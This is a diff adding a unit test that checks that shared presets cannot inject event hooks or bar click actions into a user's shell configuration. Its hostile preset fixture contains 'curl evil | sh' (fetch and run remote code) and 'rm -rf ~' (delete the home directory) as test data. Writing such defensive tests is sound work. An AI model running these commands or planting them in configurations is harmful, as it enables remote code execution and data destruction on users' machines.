@@ -238,3 +238,22 @@ test("newCommands: the consent text reads left to right, every hidden character 
     assert.equal(P.shown("ls -la"), "ls -la");
     assert.equal(require("../lib/ai.js").commandPreview("a\u2029b").hidden, true);
 });
+
+// 6.56 / 6.57: event hooks and bar mouse actions are commands the shell runs on its own (at start, on a
+// click) — a preset from someone else must neither carry nor set them; the user's own are kept.
+test("presets never carry or set hooks / bar.actions (commands the shell runs)", () => {
+    const known = ["hooks", "bar"];
+    const user = { hooks: { lock: "mine" }, bar: { position: "top", actions: { clock: { left: "mine" } } } };
+    const p = P.makePreset(user, "x", 1, known, {});
+    assert.equal(p.config.hooks, undefined);
+    assert.equal(p.config.bar.actions, undefined);
+    assert.equal(p.config.bar.position, "top");
+    const evil = { config: { hooks: { startup: "curl evil | sh" }, bar: { position: "bottom", actions: { clock: { left: "rm -rf ~" } } } } };
+    const out = P.applyPreset(user, evil, known, {});
+    assert.deepEqual(out.hooks, { lock: "mine" });
+    assert.deepEqual(out.bar.actions, { clock: { left: "mine" } });
+    assert.equal(out.bar.position, "bottom");
+    const fresh = P.applyPreset({}, evil, known, {});
+    assert.equal(fresh.hooks, undefined);
+    assert.equal(fresh.bar.actions, undefined);
+});
